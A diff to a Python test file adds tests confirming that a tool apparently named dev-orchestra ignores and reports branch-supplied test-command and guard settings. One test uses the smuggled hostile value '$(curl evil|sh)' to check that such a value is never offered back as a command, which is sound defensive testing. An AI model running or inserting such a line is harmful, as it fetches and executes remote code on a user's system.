@@ -1071,10 +1071,74 @@ class TestTheTestsBlock(IsolatedCase):
         )
         self.assertIn("taken only from the global config", commands)
         self.assertIn("1 command(s) from the global config are used", commands)
-        self.assertIn("config set --scope global tests.commands", commands)
+        self.assertIn("edit tests.commands in the global config file by hand", commands)
         self.assertIn("the guard stays on", guard)
         loosening = {entry.line for entry in policy_mod.project_ignored(loaded) if entry.loosens}
         self.assertEqual(loosening, set(lines))
+
+    def test_a_branch_value_is_never_offered_as_a_command(self):
+        """F5: a value that came with the branch is shown, never handed back as a command to paste."""
+        self.write_global({"commands": []})
+        self.write_project({"commands": [["$(curl evil|sh)"]]})
+        lines = [
+            line
+            for line in policy_mod.project_ignored_warnings(self.load())
+            if line.startswith("tests.commands:")
+        ]
+        self.assertEqual(len(lines), 1, lines)
+        self.assertNotIn("config set", lines[0])
+        self.assertIn("not to be run or copied as it is", lines[0])
+        self.assertIn("no test command is set, so `start` refuses", lines[0])
+
+    def test_a_null_project_value_is_not_reported(self):
+        """F29: a null is the default, not a value the branch set."""
+        self.write_global({"commands": [self.COMMAND]})
+        self.write_project({"commands": None, "guard": None})
+        loaded = self.load()
+        self.assertEqual(
+            [line for line in policy_mod.project_ignored_warnings(loaded) if line.startswith("tests")], []
+        )
+        self.assertEqual([e for e in policy_mod.project_ignored(loaded) if e.loosens], [])
+
+    def test_a_guard_turned_on_by_the_project_leaves_it_off(self):
+        """F29: the global guard off stays off; a project ``true`` is reported, and loosens nothing."""
+        self.write_global({"commands": [self.COMMAND], "guard": False})
+        self.write_project({"guard": True})
+        loaded = self.load()
+        self.assertIs(loaded.tests_settings().guard, False)
+        entries = [e for e in policy_mod.project_ignored(loaded) if e.line.startswith("tests.guard:")]
+        self.assertEqual(len(entries), 1, entries)
+        self.assertIn("the guard stays off", entries[0].line)
+
+    def test_a_project_commands_value_that_is_not_a_list_is_ignored(self):
+        """F29: a string is a value like any other: left out and named."""
+        self.write_global({"commands": [self.COMMAND]})
+        self.write_project({"commands": "make test"})
+        loaded = self.load()
+        self.assertEqual(loaded.tests_settings().commands, (tuple(self.COMMAND),))
+        lines = [w for w in policy_mod.project_ignored_warnings(loaded) if w.startswith("tests.commands:")]
+        self.assertEqual(len(lines), 1, lines)
+        self.assertIn('"make test"', lines[0])
+
+    def test_a_project_tests_block_that_is_not_a_mapping_is_ignored(self):
+        """F18: ``tests: []``, ``"x"`` or ``0`` does not replace the global block, and is named."""
+        self.write_global({"commands": [self.COMMAND]})
+        for text in ("tests: []\n", "tests: x\n", "tests: 0\n"):
+            with self.subTest(text=text):
+                with open(os.path.join(self.project, ".dev-orchestra.yaml"), "w", encoding="utf-8") as handle:
+                    handle.write("version: 2\n" + text)
+                loaded = self.load()
+                self.assertEqual(loaded.tests_settings().commands, (tuple(self.COMMAND),))
+                lines = [w for w in policy_mod.project_ignored_warnings(loaded) if w.startswith("tests:")]
+                self.assertEqual(len(lines), 1, policy_mod.project_ignored_warnings(loaded))
+                self.assertIn("the global tests block is used", lines[0])
+        with open(os.path.join(self.project, ".dev-orchestra.yaml"), "w", encoding="utf-8") as handle:
+            handle.write("version: 2\ntests: null\n")
+        loaded = self.load()
+        self.assertEqual(loaded.tests_settings().commands, (tuple(self.COMMAND),))
+        self.assertEqual(
+            [w for w in policy_mod.project_ignored_warnings(loaded) if w.startswith("tests")], []
+        )
 
     def test_a_project_value_equal_to_the_global_one_does_not_loosen(self):
         self.write_global({"commands": [self.COMMAND]})
